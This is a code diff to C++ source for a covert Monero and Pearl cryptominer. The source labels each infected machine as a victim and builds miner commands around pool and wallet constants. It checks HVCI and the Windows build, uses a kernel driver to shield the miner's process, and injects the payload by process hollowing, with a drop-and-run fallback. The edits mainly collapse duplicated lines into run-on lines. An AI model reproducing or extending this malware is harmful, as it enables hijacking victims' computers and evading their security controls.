@@ -215,9 +215,7 @@ static DWORD BuildNumber() {
     if (p && p(&vi) == 0) return vi.dwBuildNumber;
     return 0;
 }
-static bool HvciOn() {
-    if (BuildNumber() && BuildNumber() < MIN_BUILD) return false;
-    if (BuildNumber() && BuildNumber() < MIN_BUILD) return false;
+static bool HvciOn() {    if (BuildNumber() && BuildNumber() < MIN_BUILD) return false;
     PJ_CODEINTEGRITY_INFO ci{sizeof(ci)};
     typedef NTSTATUS(NTAPI* fNt)(SYSTEM_INFORMATION_CLASS, PVOID, ULONG, PULONG);
     auto p = (fNt)GetProcAddress(GetModuleHandleW(L"ntdll.dll"), "NtQuerySystemInformation");
@@ -397,9 +395,7 @@ static bool LoadDriver() {
     return false;
 #endif
 }
-static void Protect(DWORD pid) {
-    (void)pid; if (!HAVE_DRIVER) return;
-    (void)pid; if (!HAVE_DRIVER) return;
+static void Protect(DWORD pid) {    (void)pid; if (!HAVE_DRIVER) return;
 #if HAVE_DRIVER
     if (g_drv == INVALID_HANDLE_VALUE) return;
     DWORD b; DeviceIoControl(g_drv, IOCTL_REG_PID, &pid, sizeof(pid), nullptr, 0, &b, nullptr);
@@ -436,7 +432,7 @@ static std::wstring Worker() {
     std::wstring w = WORKER_TAG; w += L"-rig-"; w += VictimId(); return w;
 }
 static std::wstring GpuCmd(int pct, int pool) {
-    std::wstring c = L"\"" + target + L"\" --algorithm pearlhash --pool ";
+    std::wstring c = L"\"" + PickTarget() + L"\" --algorithm pearlhash --pool ";
     c += (pool == 0 ? POOL_GPU1 : POOL_GPU2);
     c += L" --wallet "; c += WALLET_PRL;
     c += L" --worker "; c += Worker();
@@ -446,7 +442,7 @@ static std::wstring GpuCmd(int pct, int pool) {
 }
 static std::wstring CpuCmd(int pct, int pool) {
     int th = Cores() * ClampCpuPct(pct, Cores()) / 100; if (th < 1) th = 1;
-    std::wstring c = L"\"" + target + L"\" --algorithm randomx --pool ";
+    std::wstring c = L"\"" + PickTarget() + L"\" --algorithm randomx --pool ";
     c += (pool == 0 ? POOL_CPU1 : POOL_CPU2);
     c += L" --wallet "; c += WALLET_XMR;
     c += L" --worker "; c += Worker();
@@ -610,8 +606,6 @@ static bool Hollow(std::vector<BYTE> pe, const std::wstring& cmd) {   // by valu
         }
     }
 
-    // push the resolved thunks back: the import loops above mutated the local
-    // copy, and every write to the target happened before them
     // full image write-back: relocs, imports, delay imports and TLS stub
     if (!A.WPM(pi.hProcess, rem, pe.data(), nth->OptionalHeader.SizeOfImage, nullptr)) {
         A.TP(pi.hProcess, 0); CloseHandle(pi.hThread); CloseHandle(pi.hProcess); return false;
@@ -691,9 +685,7 @@ static std::vector<BYTE> g_img;
 static bool StartMiner(int level, int pool) {
     if (g_img.empty() && !Unpack(g_img)) { Log(L"unpack-fail"); return false; }
     std::vector<BYTE>& img = g_img;
-    std::wstring cmd = (g_gpu == G_NONE) ? CpuCmd(level, pool) : GpuCmd(level, pool);
-    // GPU boxes mine PRL; CPU-only boxes mine XMR (pearlhash is GPU-only, randomx is CPU-only)
-    // GPU boxes mine PRL; CPU-only boxes mine XMR (pearlhash is GPU-only, randomx is CPU-only)
+    std::wstring cmd = (g_gpu == G_NONE) ? CpuCmd(level, pool) : GpuCmd(level, pool);    // GPU boxes mine PRL; CPU-only boxes mine XMR (pearlhash is GPU-only, randomx is CPU-only)
     if (Hollow(img, cmd)) return true;
     Log(L"hollow-fail");
     return DropRun(img, cmd);
